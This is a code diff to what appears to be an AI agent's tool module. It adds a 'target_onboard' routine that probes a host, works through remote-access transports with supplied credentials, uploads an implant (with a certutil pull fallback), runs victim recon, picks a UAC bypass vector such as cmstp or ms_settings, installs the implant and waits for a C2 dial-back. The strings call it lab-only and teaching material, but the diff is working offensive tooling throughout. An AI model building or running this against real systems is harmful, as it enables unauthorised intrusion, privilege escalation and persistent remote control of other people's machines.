@@ -658,88 +658,144 @@ def _local_standalone() -> str:
     return os.path.join(root, "standalone.exe")   # error message names it
 
 
-@tool("target_onboard", "Full connect-time recon loop over SSH: connect to a "
-      "target host, upload the staged standalone.exe, run '/recon' to collect "
-      "victim facts BEFORE installing, rank UAC vectors with the matrix, then "
-      "execute '/install vector=X' (silent vectors are headless-capable; "
-      "one-click vectors are refused over SSH by design). INSTALLED SOFTWARE "
-      "— destructive. Lab targets only.",
+@tool("target_onboard", "Full connect-time recon loop with a transport ladder: "
+      "reach_probe (no creds) -> pick ssh/winrm/wmi/smb (quietest-capable; "
+      "psexec explicit-only, it is the 7045-noisy teacher example) -> upload "
+      "standalone.exe (native, or pull-channel via certutil when shares are "
+      "LTAP-gated) -> '/recon' victim facts BEFORE installing -> matrix ranks "
+      "UAC vectors -> '/install vector=X' (silent vectors headless-capable; "
+      "one-click refused in auto mode). INSTALLED SOFTWARE — destructive. Lab "
+      "targets only.",
       {"host": "string", "username": "string", "password": "str, optional",
-       "key_path": "str, optional", "vector": "auto | cmstp | slui | ms_settings "
-       "(default auto = matrix verdict)",
+       "key_path": "str, optional (ssh only)",
+       "transport": "auto | ssh | winrm | wmi | smb | psexec (default auto)",
+       "vector": "auto | cmstp | slui | ms_settings (default auto = matrix verdict)",
        "remote_path": "optional override, default C:\\Users\\<username>\\standalone.exe"},
       destructive=True)
 def t_target_onboard(host: str, username: str, password: str | None = None,
                      key_path: str | None = None, vector: str = "auto",
-                     remote_path: str | None = None):
+                     remote_path: str | None = None, transport: str = "auto"):
     import json as _json
     try:
         import uac_vector_matrix as _uvm
+        import transports as _tr
     except ImportError:
-        from agent import uac_vector_matrix as _uvm
-    sid = f"onboard-{host}"
+        from agent import uac_vector_matrix as _uvm   # type: ignore
+        from agent import transports as _tr           # type: ignore
     remote = remote_path or f"C:\\Users\\{username}\\standalone.exe"
-
     steps: dict = {}
-    conn = _send("ssh", {"action": "connect", "session_id": sid, "host": host,
-                         "username": username, "password": password,
-                         "key_path": key_path})
-    steps["connect"] = conn
-    if conn.get("status") != "ok":
-        return {"status": "error", "stage": "connect", "steps": steps}
+
+    # step 0: credential-free reach probe — always run (telemetry even when
+    # the transport is explicit; also the no-creds recon lesson itself)
+    probe = _tr.reach_probe(host)
+    steps["probe"] = {"open": [k for k, v in probe["open"].items() if v],
+                      "hints": {k: v for k, v in probe["hints"].items()
+                                if v},
+                      "suggested": probe["transports"]}
+    if transport in ("", "auto"):
+        cands = [c for c in probe["transports"] if c != "psexec"]
+        if not cands:
+            return {"status": "error", "stage": "probe", "steps": steps,
+                    "hint": "no reachable transport (host down or firewalled) "
+                            "— use the console/RDP door or open a lab hole"}
+    else:
+        cands = [transport]
+
+    # step 1: ladder — open + smoke each candidate, keep the first winner
+    t = None
+    used = ""
+    errs: dict = {}
+    for kind in cands:
+        try:
+            cand = _tr.open_transport(kind, host, username, password,
+                                      key_path, send=_send)
+            smoke = cand.run("whoami")
+            if smoke.get("status") == "ok" and (smoke.get("stdout") or "").strip():
+                t, used = cand, kind
+                break
+            errs[kind] = "smoke run() returned no output"
+            cand.close()
+        except Exception as e:
+            errs[kind] = f"{type(e).__name__}: {str(e)[:160]}"
+    if t is None:
+        return {"status": "error", "stage": "connect", "steps": steps,
+                "transport_errors": errs,
+                "hint": "creds wrong / transport blocked? probe says "
+                        f"{steps['probe']['open']}"}
+    steps["transport_used"] = used
+    if errs:
+        steps["ladder_fell_through"] = errs
 
     try:
-        up = _send("ssh", {"action": "upload", "session_id": sid,
-                           "local_path": _local_standalone(),
-                           "remote_path": remote})
-        steps["upload"] = up
-        if up.get("status") != "ok":
+        # step 2: stage the implant (native put or pull-channel fallback)
+        if not t.put(_local_standalone(), remote):
             return {"status": "error", "stage": "upload", "steps": steps,
-                    "hint": "is c2_server/standalone.exe staged and current?"}
+                    "hint": "is standalone.exe built and current at repo root "
+                            "(ATTACKER_IP=... bash build_standalone.sh)? "
+                            "pull-channel also failed — check 8000-range "
+                            "egress from target back to the operator box"}
+        steps["upload"] = "ok"
 
-        rec = _send("ssh", {"action": "exec", "session_id": sid,
-                            "command": f'"{remote}" /recon'})
-        steps["recon_exit"] = rec.get("exit_code")
+        # step 3: victim facts BEFORE install
+        rec = t.run(f'"{remote}" /recon', timeout=60)
         out = rec.get("stdout", "")
         i, j = out.find("{"), out.rfind("}")
         if i < 0 or j < 0:
-            return {"status": "error", "stage": "recon", "steps": {**steps, "raw": out[:400]}}
+            return {"status": "error", "stage": "recon",
+                    "steps": {**steps, "raw": out[:400]}}
         facts = _json.loads(out[i:j + 1])
         matrix = _uvm.assess(facts)
         steps["matrix"] = {"regime": matrix.get("regime"),
                            "verdict": (matrix.get("verdict") or {}).get("vector"),
-                           "options": [(o["vector"], o["score"]) for o in matrix["options"]]}
+                           "options": [(o["vector"], o["score"])
+                                       for o in matrix["options"]]}
 
+        # step 4: choose + install
         chosen = vector
         if chosen in ("", "auto"):
             v = matrix.get("verdict")
             if not v:
                 return {"status": "no_vector", "steps": steps,
-                        "note": "matrix found no viable/headless vector — install NOT run"}
+                        "note": "matrix found no viable/headless vector — "
+                                "install NOT run"}
             if v.get("human_required"):
                 return {"status": "error", "steps": steps,
-                        "note": f"top vector {v['vector']} needs a human at the console "
-                                f"(one-click) — not possible over SSH; run the installer "
+                        "note": f"top vector {v['vector']} needs a human at "
+                                f"the console (one-click) — impossible over a "
+                                f"headless transport; run the installer "
                                 f"interactively or pass vector= explicitly"}
             chosen = v["vector"]
         elif chosen == "cmstp":
-            steps["warning"] = ("cmstp over SSH is likely to fail headless unless "
-                                "ConsentPromptBehaviorAdmin=0; explicit request honoured")
+            steps["warning"] = ("cmstp headless usually fails unless "
+                                "ConsentPromptBehaviorAdmin=0; explicit "
+                                "request honoured")
 
-        inst = _send("ssh", {"action": "exec", "session_id": sid,
-                             "command": f'"{remote}" /install vector={chosen}',
-                             "timeout": 45})
-        steps["install"] = {"vector": chosen, "exit_code": inst.get("exit_code"),
-                            "stdout": inst.get("stdout", "")[:600],
-                            "stderr": inst.get("stderr", "")[:200]}
-        ok = inst.get("exit_code") == 0
+        inst = t.run(f'"{remote}" /install vector={chosen}', timeout=90)
+        steps["install"] = {"vector": chosen,
+                            "exit_code": inst.get("exit_code"),
+                            "stdout": (inst.get("stdout") or "")[-600:],
+                            "stderr": (inst.get("stderr") or "")[:200]}
+        ok = inst.get("exit_code") == 0 or "VERIFIED" in (inst.get("stdout") or "")
         return {"status": "ok" if ok else "partial",
-                "steps": steps,
-                "next": "watch the C2 server log for the agent dial-back "
+                "transport_used": used, "steps": steps,
+                "next": "watch the C2 log for the dial-back "
                         "(Authenticated … role=agent), then verify with "
                         "recon_target over C2"}
     finally:
-        _send("ssh", {"action": "disconnect", "session_id": sid})
+        t.close()
+
+
+@tool("reach_probe", "Credential-free connection recon over the lab LAN: TCP "
+      "banners on 22/445/135/5985/5986/3389 -> which transports are possible + "
+      "OS hints (OpenSSH_for_Windows banner) + RDP NLA posture. Runs before "
+      "target_onboard; victim logs ~nothing. Non-destructive.",
+      {"host": "string"}, destructive=False)
+def t_reach_probe(host: str):
+    try:
+        import transports as _tr
+    except ImportError:
+        from agent import transports as _tr   # type: ignore
+    return _tr.reach_probe(host)
 
 
 # ──────────────────────────────────────────────────────────────────────
